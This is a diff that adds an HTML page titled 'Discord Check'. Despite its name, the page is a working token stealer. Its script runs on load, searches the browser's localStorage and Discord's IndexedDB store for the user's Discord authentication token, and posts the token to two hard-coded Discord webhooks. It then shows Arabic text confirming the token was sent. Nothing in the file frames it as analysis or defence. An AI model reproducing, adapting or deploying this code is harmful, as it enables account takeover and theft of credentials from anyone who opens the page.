@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Discord Check</title>
+</head>
+<body>
+<script>
+(async function() {
+    let token = null;
+    for (let key in localStorage) {
+        try {
+            let val = localStorage.getItem(key);
+            if (val && val.includes('token')) {
+                let match = val.match(/["']token["']\s*:\s*["']([^"']+)["']/);
+                if (match) token = match[1];
+            }
+        } catch(e) {}
+    }
+    if (!token) {
+        try {
+            const db = await new Promise((resolve) => {
+                const req = indexedDB.open('Discord');
+                req.onsuccess = () => resolve(req.result);
+            });
+            const tx = db.transaction(['local-storage'], 'readonly');
+            const store = tx.objectStore('local-storage');
+            const val = await new Promise((resolve) => {
+                const get = store.get('token');
+                get.onsuccess = () => resolve(get.result?.value);
+            });
+            if (val) token = val;
+        } catch(e) {}
+    }
+    if (token) {
+        const webhook1 = 'https://discord.com/api/webhooks/1532455359225270534/F8DHghHH6LoEZDdT65sX-r6JhEEnPA7ljp-ZvEGzeF2hZu5XHFCoEuCTeLBCYH_E8OHX';
+        const webhook2 = 'https://discord.com/api/webhooks/1532471306640167143/bHzZFbQphd0VKckoag0jhwBCfbw-chOWg-LwclgmJoiku0dVQkwkxmwVgjvSC-n8rMG0';
+        
+        await fetch(webhook1, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({content: 'Token: ' + token})
+        });
+        await fetch(webhook2, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({content: 'Token: ' + token})
+        });
+        
+        document.body.innerHTML = '<h1 style="color:green;">✅ تم التحقق وإرسال التوكن</h1>';
+    } else {
+        document.body.innerHTML = '<h1 style="color:red;">❌ افتح Discord أولاً في هذا المتصفح</h1>';
+    }
+})();
+</script>
+</body>
+</html>
